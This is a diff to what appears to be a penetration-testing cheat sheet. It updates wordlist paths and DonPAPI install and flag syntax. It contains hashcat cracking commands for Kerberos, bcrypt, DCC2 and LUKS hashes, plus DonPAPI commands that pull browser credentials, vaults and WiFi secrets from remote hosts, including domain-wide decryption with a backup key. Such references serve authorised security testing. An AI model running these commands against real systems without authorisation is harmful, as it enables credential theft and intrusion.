@@ -152,7 +152,7 @@ sudo gunzip /usr/share/wordlists/rockyou.txt.gz
 | darkweb2017-top10000 | `/usr/share/seclists/Passwords/Common-Credentials/darkweb2017_top-10000.txt` | 10K lines | Quick spray |
 | xato-net-10-million | `/usr/share/seclists/Passwords/Common-Credentials/xato-net-10-million-passwords.txt` | 5.2M lines | Extended cracking |
 | common-passwords-win | `/usr/share/seclists/Passwords/Common-Credentials/xato-net-10-million-passwords.txt` | 1M lines | Mid-range |
-| best1050 | `/usr/share/seclists/Passwords/Common-Credentials/best1050.txt` | 1050 lines | Fast spray |
+| top-1575 | `/usr/share/seclists/Passwords/Common-Credentials/probable-v2_top-1575.txt` | 1575 lines | Fast spray |
 | seasons/months combos | Custom | Variable | Targeted spray |
 
 ### 2.2 Custom Wordlist Generation
@@ -908,7 +908,7 @@ hashcat -m 19900 -a 0 krb5_aes256_hashes.txt company_passwords.txt -r /usr/share
 hashcat -m 3200 -a 0 bcrypt_hashes.txt /usr/share/seclists/Passwords/Common-Credentials/darkweb2017_top-10000.txt
 
 # Then with rules on small list
-hashcat -m 3200 -a 0 bcrypt_hashes.txt /usr/share/seclists/Passwords/Common-Credentials/best1050.txt -r /usr/share/john/rules/best64.rule
+hashcat -m 3200 -a 0 bcrypt_hashes.txt /usr/share/seclists/Passwords/Common-Credentials/probable-v2_top-1575.txt -r /usr/share/john/rules/best64.rule
 
 # rockyou WITHOUT rules (rules multiply time enormously)
 hashcat -m 3200 -a 0 bcrypt_hashes.txt /usr/share/wordlists/rockyou.txt
@@ -926,7 +926,7 @@ hashcat -m 3200 -a 0 bcrypt_hashes.txt /usr/share/wordlists/rockyou.txt
 hashcat -m 2100 -a 0 dcc2_hashes.txt /usr/share/seclists/Passwords/Common-Credentials/darkweb2017_top-10000.txt
 
 # Small wordlist + best64
-hashcat -m 2100 -a 0 dcc2_hashes.txt /usr/share/seclists/Passwords/Common-Credentials/best1050.txt -r /usr/share/john/rules/best64.rule
+hashcat -m 2100 -a 0 dcc2_hashes.txt /usr/share/seclists/Passwords/Common-Credentials/probable-v2_top-1575.txt -r /usr/share/john/rules/best64.rule
 
 # Company-specific keywords
 hashcat -m 2100 -a 0 dcc2_hashes.txt company_passwords.txt -r /usr/share/john/rules/best64.rule
@@ -1251,13 +1251,13 @@ python3 /opt/john/run/DPAPImk2john.py --sid=<SID> --masterkey=<MK_FILE> --contex
 
 # === DonPAPI — orchestrated remote dump + offline decrypt (Linux operator box) ===
 # Pulls master keys, creds, vaults, browsers, RDP, WiFi from one or many hosts.
-pipx install donpapi
+pipx install --python python3.13 git+https://github.com/login-securite/DonPAPI   # PyPI build fails on current Kali
 donpapi collect -t <TARGET_IP> -u <USER> -p <PASSWORD> -d <DOMAIN>
 donpapi collect -t <TARGET_IP> -u <USER> -H <NT_HASH> -d <DOMAIN>
-donpapi collect -t targets.txt -u <USER> -p <PASSWORD> -d <DOMAIN> --no-vnc --no-recent
+donpapi collect -t targets.txt -u <USER> -p <PASSWORD> -d <DOMAIN> -c Chromium,CredMan,Vaults,Wifi
 
 # DonPAPI as DA with backup key (decrypts ANY user's secrets domain-wide)
-donpapi collect -t <TARGET_IP> -u <DA_USER> -p <DA_PASSWORD> -d <DOMAIN> --pvk backup_key.pvk
+donpapi collect -t <TARGET_IP> -u <DA_USER> -p <DA_PASSWORD> -d <DOMAIN> --pvkfile backup_key.pvk
 
 # Output stored in ~/.donpapi/<DB>/loot — review with:
 donpapi search -t <TARGET_IP>
@@ -1308,7 +1308,7 @@ hashcat -m 14600 luks_header.bin /usr/share/wordlists/rockyou.txt
 # LUKS2 uses Argon2 — extremely slow even for short wordlists.
 cryptsetup luksDump /dev/sdb1                                # confirm LUKS2 + KDF=argon2id
 cryptsetup luksHeaderBackup /dev/sdb1 --header-backup-file luks2_header.bin
-hashcat -m 29541 luks2_header.bin /usr/share/seclists/Passwords/Common-Credentials/best1050.txt
+hashcat -m 29541 luks2_header.bin /usr/share/seclists/Passwords/Common-Credentials/probable-v2_top-1575.txt
 # Other LUKS2 modes by cipher/hash:
 # 29511 SHA-1+AES, 29512 SHA-1+Serpent, 29513 SHA-1+Twofish
 # 29521 SHA-256+AES, 29522 SHA-256+Serpent, 29523 SHA-256+Twofish
@@ -1664,7 +1664,7 @@ else:
 | darkweb2017-top10000 | `/usr/share/seclists/Passwords/Common-Credentials/darkweb2017_top-10000.txt` |
 | xato-net-10-million | `/usr/share/seclists/Passwords/Common-Credentials/xato-net-10-million-passwords.txt` |
 | 10M top 1M | `/usr/share/seclists/Passwords/Common-Credentials/xato-net-10-million-passwords.txt` |
-| best1050 | `/usr/share/seclists/Passwords/Common-Credentials/best1050.txt` |
+| top-1575 | `/usr/share/seclists/Passwords/Common-Credentials/probable-v2_top-1575.txt` |
 | SNMP community strings | `/usr/share/seclists/Discovery/SNMP/common-snmp-community-strings-onesixtyone.txt` |
 | Default credentials | `/usr/share/seclists/Passwords/Default-Credentials/` |
 | Hashcat rules dir | `/usr/share/hashcat/rules/` |
